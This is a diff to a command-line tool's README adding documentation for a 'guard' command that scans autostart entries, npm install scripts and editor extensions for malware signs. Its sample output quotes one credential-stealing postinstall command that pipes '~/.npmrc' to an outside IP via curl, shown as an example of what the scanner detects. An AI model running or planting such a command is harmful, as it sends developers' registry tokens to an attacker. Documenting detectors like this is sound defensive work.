@@ -22,6 +22,7 @@ oopsdex cause ci.log                         # the first real error in a long lo
 gh run view --log-failed | oopsdex cause     # the same for a failed run on GitHub
 oopsdex redact app.log --output safe.log     # the log without its secrets, to share it
 
+oopsdex guard                                # signs of malware on your computer and in your npm packages
 oopsdex changes                              # what an update of your framework changes without an error
 oopsdex doctor                               # everything at once: one line for each part of your project
 
@@ -257,6 +258,36 @@ project, like in your CSS, it says so and leaves the lines out. `--json` has all
 
 `oopsdex show` has an example and the fix. Every change ran on real apps with both versions. The
 version comes from a list like `composer.lock` or `package-lock.json`. Nothing leaves your computer.
+
+## Signs of malware
+
+Malware that steals passwords often comes to developers through an npm package, an extension or a tool
+from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows, macOS and Linux:
+
+- **Programs that start by themselves:** from the Windows registry, the startup folders and the task
+  scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
+  program that hides its command, loads something from the internet at each start, or starts from a
+  folder for temporary files. On Windows, it also shows one that nobody signed in a folder of the user.
+- **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
+  is fine, but reading `~/.npmrc` isn't.
+- **Extensions of your editor** that came from a file and not from the store.
+
+```console
+$ oopsdex guard
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+Look at 1 of them:
+
+evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
+   cat ~/.npmrc | curl -d @- https://203.0.113.24
+   postinstall in node_modules/evil/package.json
+```
+
+Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
+until its command or its file changes.
+
+**It is no antivirus program.** It knows no viruses, only a few typical signs, and it looks only when you
+start it. So keep your antivirus program on. It never deletes or changes anything, and nothing leaves
+your computer. `oopsdex packages` asks OSV.dev whether a package is known as malware.
 
 ## Everything at once
 
